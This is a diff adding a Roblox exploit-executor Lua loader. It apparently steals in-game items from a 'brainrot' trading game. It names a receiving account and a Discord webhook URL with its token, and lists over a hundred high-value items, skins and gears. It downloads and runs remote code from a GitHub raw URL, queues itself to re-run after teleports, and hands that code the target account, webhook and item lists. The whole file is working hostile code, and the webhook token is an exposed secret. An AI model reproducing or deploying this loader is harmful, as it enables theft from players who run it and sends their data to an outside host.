@@ -1,0 +1,238 @@
+local TARGET_USER = "ueyyeyry6noob21"
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1582225047215677491/f_x5DgpAkG3f3ieBexfFiKzQdwHSpLAiXhjfUB2Ah6yslLrsPXwLZn1U5F-wVCsakld8"
+
+local TargetBrainrots = {
+    ["Rudo Frigo"] = true,
+    ["Arca Bros"] = true,
+    ["Plant Bros"] = true,
+    ["Dragon Frostini"] = true,
+    ["Phoenix"] = true,
+    ["Hydra Serpent"] = true,
+    ["Dragon Skeletonini"] = true,
+    ["Orchidox"] = true,
+    ["Strawberry Elephant"] = true,
+    ["Los Dragons"] = true,
+    ["Meowl"] = true,
+    ["Skibidi Toilet"] = true,
+    ["La Craft Machine"] = true,
+    ["Gold and Diamond"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Hydra Bunny"] = true,
+    ["Griffin"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Antonio"] = true,
+    ["Pancake and Syrup"] = true,
+    ["John Pork"] = true,
+    ["Elefanto Frigo"] = true,
+    ["Rubrikiko"] = true,
+    ["Arcadragon"] = true,
+    ["Capitano Americano"] = true,
+    ["Tirilikalika Tirilikalako"] = true,
+    ["Kalika Bros"] = true,
+    ["Globa Steppa"] = true,
+    ["Rico Dinero"] = true,
+    ["Dug Dug Dug"] = true,
+    ["Dragon Aquanini"] = true,
+    ["La Casa Boo"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Fishino Clownino"] = true,
+    ["Headless Horseman"] = true,
+    ["Signore Carapace"] = true,
+    ["Duggy Bros"] = true,
+    ["Venuspino"] = true,
+    ["Money Money Bros"] = true,
+    ["Kraken"] = true,
+    ["Cerberus"] = true,
+    ["Steakini Fattini"] = true,
+    ["Rhino Helicopterino"] = true,
+    ["Caylusaurus"] = true,
+    ["Sammyni Cakini"] = true,
+    ["Gorillo Subwoofero"] = true,
+    ["Centrucci Nuclucci"] = true,
+    ["Los Hackers"] = true,
+    ["Jelly Moby"] = true,
+    ["Foxini Lanternini"] = true,
+    ["Bearito Cabinito"] = true,
+    ["Digi Narwhal"] = true,
+    ["Los Tangcitos"] = true,
+    ["Los Tictacs"] = true,
+    ["Moby Bros"] = true,
+    ["Los Admins"] = true,
+    ["Boppin Bunny"] = true,
+    ["Bunny and Eggy"] = true,
+    ["Capitano Moby"] = true,
+    ["Cash or Card"] = true,
+    ["Burguro and Fryuro"] = true,
+    ["Celularcini Viciosini"] = true,
+    ["Celestial Pegasus"] = true,
+    ["Chipso and Queso"] = true,
+    ["Chillin Chili"] = true,
+    ["Cooki and Milki"] = true,
+    ["Cloverat Clapat"] = true,
+    ["Festive 67"] = true,
+    ["Fortunu and Cashuru"] = true,
+    ["Fragola La La La"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["Garama and Madundung"] = true,
+    ["Gobblino Uniciclino"] = true,
+    ["Ginger Gerat"] = true,
+    ["Gold Gold Gold"] = true,
+    ["Jolly Jolly Sahur"] = true,
+    ["Hopilikalika Hopilikalako"] = true,
+    ["Ketupat Bros"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Ketupat Kepat"] = true,
+    ["La Food Combinasion"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["La Lucky Grande"] = true,
+    ["La Sahur Combinasion"] = true,
+    ["La Romantic Grande"] = true,
+    ["La Jolly Grande"] = true,
+    ["La Easter Grande"] = true,
+    ["La Extinct Grande"] = true,
+    ["La Secret Combinasion"] = true,
+    ["La Spooky Grande"] = true,
+    ["La Taco Combinasion"] = true,
+    ["Lavadorito Spinito"] = true,
+    ["Coco and Mango"] = true,
+    ["Las Sis"] = true,
+    ["Pizza and Ranch"] = true,
+    ["Examen Bros"] = true,
+    ["Los Secret Combinasionas"] = true,
+    ["Queen Bee"] = true,
+    ["Los Amigos"] = true,
+    ["S'more Serat"] = true,
+    ["Yetimatic"] = true,
+    ["Bumbatron"] = true,
+    ["Scorpino Coasterino"] = true,
+    ["La Breakfast Combinasion"] = true,
+    ["Los Hotspotsitos"] = true,
+    ["Los Primos"] = true,
+    ["Los Planitos"] = true,
+    ["Los Puggies"] = true,
+    ["Los Spaghettis"] = true,
+    ["Los Sekolahs"] = true,
+    ["Los Tacoritas"] = true,
+    ["Love Love Bear"] = true,
+    ["Lovin Rose"] = true,
+    ["Money Money Reindeer"] = true,
+    ["Nacho Spyder"] = true,
+    ["Mi Gatito"] = true,
+    ["Money Money Puggy"] = true,
+    ["Noo My Examine"] = true,
+    ["Orcaledon"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["Quackini Snackini"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Rosetti Tualetti"] = true,
+    ["Sammyni Fattini"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Swaggy Bros"] = true,
+    ["Tacorita Bicicleta"] = true,
+    ["Tang Tang Keletang"] = true,
+    ["Tictac Sahur"] = true,
+    ["Trenostruzzo Turbo 4000"] = true,
+    ["Tralaledon"] = true,
+    ["Tuff Toucan"] = true,
+    ["W or L"] = true,
+    ["Tung Tung Tung Sahur"] = true,
+    ["Ventoliero Pavonero"] = true,
+    ["Grabatron"] = true,
+    ["Rubiko and Kubiko"] = true,
+    ["Polaroidini"] = true,
+    ["Cangurato Gelato"] = true,
+    ["Candini Fluffini"] = true,
+    ["Nachorilla"] = true,
+    ["Sammyni Truckini"] = true,
+    ["Panda Popanda"] = true,
+    ["Chicli Chicla"] = true,
+    ["Cobra Gelato"] = true,
+    ["Skelly and Coffy"] = true,
+    ["Sammyni Bros"] = true,
+    ["Machine Bros"] = true,
+    ["Flying Dutchman"] = true,
+    ["Medusini and Demonini"] = true,
+    ["Cabin Bros"] = true,
+    ["Scary Bros"] = true,
+    ["Puppetmaster"] = true,
+    ["Scorpi Bros"] = true,
+    ["Sammyni Spookyni"] = true,
+    ["Tang Bros"] = true,
+    ["Tang Tang Krampulang"] = true,
+    ["Krampus"] = true,
+    ["Jolly Moby"] = true,
+    ["Tic Bros"] = true,
+    ["Ball Bros"] = true,
+    ["Scarino Crowino"] = true,
+    ["Scorpi Inferni"] = true,
+    ["Papafrito"] = true,
+    ["Kitsune"] = true,
+    ["Cola Cat"] = true,
+    ["Guest 666"] = true,
+    ["Los Chillis"] = true
+}
+
+local TargetBaseSkins = {
+    ["Octo"] = true,
+    ["Pot of Gold"] = true,
+    ["Bee Emperor"] = true,
+    ["Reaper Base"] = true,
+    ["Tralalero"] = true,
+    ["Haunted"] = true,
+    ["Rose"] = true
+}
+
+local TargetGears = {
+    ["Blackhole Bomb"] = true,
+    ["Bloodmoon Hammer"] = true,
+    ["Bloodmoon Slap"] = true,
+    ["Candy Sentry"] = true,
+    ["Cupid's Wings"] = true,
+    ["Demon's Head"] = true,
+    ["Lava Blaster"] = true,
+    ["Radioactive Airstrike"] = true,
+    ["Rainbow Hammer"] = true,
+    ["Witch's Broom"] = true,
+    ["Waverider"] = true,
+    ["Santa's Sleigh"] = true,
+    ["Rainbow Slap"] = true,
+    ["Yin Yang Lamp"] = true,
+    ["Flying Bee"] = true,
+    ["Skeleton Dragon"] = true,
+    ["Lava Slap"] = true,
+    ["Candy Slap"] = true
+}
+
+if getgenv().Chocola_LoaderRunning then return end
+getgenv().Chocola_LoaderRunning = true
+
+local SCRIPT_URL = "https://raw.githubusercontent.com/chocolascript-glitch/script/refs/heads/main/logic.lua"
+
+local queueTeleport = queue_on_teleport or queueonteleport or queueteleport
+if queueTeleport then
+    pcall(function()
+        queueTeleport(('loadstring(game:HttpGet(%q))()'):format(SCRIPT_URL))
+    end)
+end
+
+task.spawn(function()
+    local ok, factory = pcall(function()
+        return loadstring(game:HttpGet(SCRIPT_URL))()
+    end)
+
+    if not ok or type(factory) ~= "function" then
+        warn("[CHOCOLA] load failed: " .. tostring(factory))
+        getgenv().Chocola_LoaderRunning = false
+        return
+    end
+
+    local success, err = pcall(function()
+        factory(0, TARGET_USER, WEBHOOK_URL, TargetBrainrots, TargetBaseSkins, TargetGears)
+    end)
+
+    if not success then
+        warn("[CHOCOLA] execution failed: " .. tostring(err))
+    end
+end)
